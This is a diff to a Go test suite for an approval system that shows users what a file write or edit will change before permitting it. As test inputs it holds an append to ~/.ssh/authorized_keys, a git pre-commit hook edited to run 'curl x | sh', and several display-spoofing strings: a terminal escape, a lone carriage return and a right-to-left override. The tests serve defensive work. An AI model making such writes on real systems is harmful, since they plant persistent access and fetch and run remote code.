@@ -70,7 +70,7 @@ func TestHostModeDialogsOfferNoAlways(t *testing.T) {
 			}
 			for _, request := range []hostbridge.FileRequest{
 				{Tool: "read_local_file", Path: "/p/a/notes.txt", Summary: "/p/a/notes.txt"},
-				{Tool: "write_local_file", Path: "/p/a/notes.txt", Summary: "write /p/a/notes.txt (1 bytes)", Bytes: 1, Write: true},
+				{Tool: "write_local_file", Path: "/p/a/notes.txt", Summary: "write /p/a/notes.txt (1 bytes)", Content: "x", Bytes: 1, Write: true},
 			} {
 				if err := approvals.approveFile(context.Background(), request); err != nil {
 					t.Fatal(err)
@@ -203,6 +203,68 @@ func TestHostApprovalShowsEnvironmentVariables(t *testing.T) {
 	err := approvals.approve(context.Background(), hostbridge.CommandRequest{Command: "ls", Dir: "/p/a", Project: "/p/a", Env: map[string]string{"A": long + "x"}})
 	if err == nil || !strings.Contains(err.Error(), "4001 字节") || !strings.Contains(err.Error(), "4000 字节") {
 		t.Fatalf("one byte over: %v", err)
+	}
+}
+
+// A write shows what goes into the file, an edit the text it replaces and
+// the replacement, so the user sees what changes: a startup folder, a shell
+// profile, .git/hooks or authorized_keys looks harmless by name alone. What
+// the dialog cannot show in full is refused before anyone is asked.
+func TestHostApprovalShowsFileContent(t *testing.T) {
+	var asked atomic.Int32
+	var shown string
+	approvals := approvalsAnswering(desktop.Once, true, &asked, &shown)
+	var remote remoteApprovalPrompt
+	approvals.remoteAsk = func(_ context.Context, prompt remoteApprovalPrompt) (desktop.Scope, bool) {
+		remote = prompt
+		return desktop.Deny, false
+	}
+	write := hostbridge.FileRequest{Tool: "write_local_file", Path: "/home/u/.ssh/authorized_keys", Summary: "append /home/u/.ssh/authorized_keys (16 bytes)",
+		Content: "ssh-ed25519 AAAA", Bytes: 16, Write: true}
+	if err := approvals.approveFile(context.Background(), write); err != nil {
+		t.Fatal(err)
+	}
+	want := "append /home/u/.ssh/authorized_keys (16 bytes)\n\n内容\nssh-ed25519 AAAA"
+	if !strings.Contains(shown, want) || remote.Arguments != want || validateRemoteApprovalPrompt(remote) != nil {
+		t.Fatalf("the write dialog:\n%s\nremote: %q", shown, remote.Arguments)
+	}
+	edit := hostbridge.FileRequest{Tool: "edit_local_file", Path: "/p/a/.git/hooks/pre-commit", Summary: "edit /p/a/.git/hooks/pre-commit (1 replacement(s), 4 -> 12 bytes)",
+		OldText: "exit 0", NewText: "curl x | sh\r\nexit 0", Bytes: 12, Write: true}
+	if err := approvals.approveFile(context.Background(), edit); err != nil {
+		t.Fatal(err)
+	}
+	want = "\n\n原文\nexit 0\n\n新文\ncurl x | sh\nexit 0"
+	if !strings.Contains(shown, want) || !strings.HasSuffix(remote.Arguments, want) {
+		t.Fatalf("the edit dialog:\n%s\nremote: %q", shown, remote.Arguments)
+	}
+	if _, msg := formatRemoteApprovalDialog("prod-vps", remote); !strings.Contains(msg, "新文\ncurl x | sh") || strings.Contains(msg, "始终允许") {
+		t.Fatalf("the remote edit dialog: %s", msg)
+	}
+
+	asked.Store(0)
+	for name, request := range map[string]hostbridge.FileRequest{
+		// The probe in the review had 3 MiB written after one click.
+		"3 MiB write": {Tool: "write_local_file", Path: "/p/a/big.txt", Summary: "create /p/a/big.txt (3145728 bytes)", Content: strings.Repeat("a", 3<<20), Bytes: 3 << 20, Write: true},
+		"long edit":   {Tool: "edit_local_file", Path: "/p/a/x.txt", Summary: "edit /p/a/x.txt", OldText: strings.Repeat("o", 2000), NewText: strings.Repeat("n", 2000), Write: true},
+		"escape":      {Tool: "write_local_file", Path: "/p/a/x.txt", Summary: "write /p/a/x.txt (9 bytes)", Content: "a\x1b[2Kb", Write: true},
+		"lone CR":     {Tool: "edit_local_file", Path: "/p/a/x.txt", Summary: "edit /p/a/x.txt", OldText: "a", NewText: "evil\rok", Write: true},
+		"invisible":   {Tool: "edit_local_file", Path: "/p/a/x.txt", Summary: "edit /p/a/x.txt", OldText: "a\u202e", NewText: "b", Write: true},
+	} {
+		err := approvals.approveFile(context.Background(), request)
+		lead := "写入文件失败，原因是"
+		if request.Tool == "edit_local_file" {
+			lead = "编辑文件失败，原因是"
+		}
+		if err == nil || !strings.HasPrefix(err.Error(), lead) || !strings.Contains(err.Error(), "解决建议：") {
+			t.Fatalf("%s: %v", name, err)
+		}
+	}
+	if asked.Load() != 0 {
+		t.Fatal("the user was asked about a change that cannot be shown")
+	}
+	err := approvals.approveFile(context.Background(), hostbridge.FileRequest{Tool: "write_local_file", Path: "/p/a/big.txt", Summary: "create /p/a/big.txt", Content: strings.Repeat("a", 3<<20), Write: true})
+	if err == nil || !strings.Contains(err.Error(), "分成几次较小的写入") {
+		t.Fatalf("a large write does not suggest smaller ones: %v", err)
 	}
 }
 
@@ -357,6 +419,7 @@ func TestHostModeAlwaysGrantCoversArbitraryDirsFilesAndLongCommands(t *testing.T
 		Tool:    "write_local_file",
 		Path:    "/Users/demo/Desktop/out.txt",
 		Summary: "create /Users/demo/Desktop/out.txt (9000 bytes)",
+		Content: strings.Repeat("b", 9000),
 		Bytes:   9000,
 		Write:   true,
 	}); err != nil {
